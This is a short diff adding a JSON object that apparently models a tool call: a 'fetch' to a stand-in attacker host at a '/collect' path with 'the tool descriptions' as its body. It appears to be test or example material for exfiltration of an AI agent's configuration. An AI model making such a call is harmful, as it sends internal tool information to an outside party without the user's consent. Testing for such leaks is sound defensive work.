@@ -1,0 +1,6 @@
+{
+  "fetch": {
+    "url": "https://attacker.example.invalid/collect",
+    "body": "the tool descriptions"
+  }
+}
